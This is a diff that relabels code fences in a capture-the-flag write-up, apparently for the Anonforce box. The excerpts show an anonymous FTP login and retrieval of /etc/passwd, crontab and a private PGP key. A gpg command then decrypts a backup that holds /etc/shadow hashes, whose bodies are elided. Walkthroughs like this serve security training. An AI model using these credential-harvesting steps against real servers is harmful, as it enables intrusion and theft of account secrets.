@@ -32,7 +32,7 @@ The observations in this case inform a review of credential exposure prevention 
 
 ## Attack Chain Overview
 
-```
+```text
 Port Discovery (21 FTP, 22 SSH)
     
 Anonymous FTP login  walk the filesystem
@@ -104,7 +104,7 @@ Password: <blank>
 
 Once inside, the FTP root is `/` — the box serves up the whole filesystem through FTP. Useful commands:
 
-```
+```text
 ftp> ls -la
 ftp> cd /home
 ftp> ls
@@ -114,7 +114,7 @@ ftp> get user.txt
 
 ### Pull crontab and config context
 
-```
+```text
 ftp> cd /etc
 ftp> mget crontab
 ftp> mget passwd
@@ -126,7 +126,7 @@ ftp> mget passwd
 
 Listing `/` reveals `/notread` — not a standard path on Linux. Both files inside are grabbed:
 
-```
+```text
 ftp> cd /notread
 ftp> ls
 -rw-------    1 1000   1000   private.asc
@@ -153,7 +153,7 @@ cat user.txt
 
 The key header indicates the owner:
 
-```
+```text
 This is a PGP private key for: anonforce <melodias@anonforce.nsa>
 ```
 
@@ -202,7 +202,7 @@ gpg --decrypt backup_encrypted.pgp > backup_decrypted.txt
 
 Inside `backup_decrypted.txt` is the server's `/etc/shadow` at the time of backup — two hashes worth saving:
 
-```
+```text
 melodias:$1$...$...:::::::         MD5 ($1$)
 root:$6$...$...:::::::             SHA-512 ($6$)
 ```
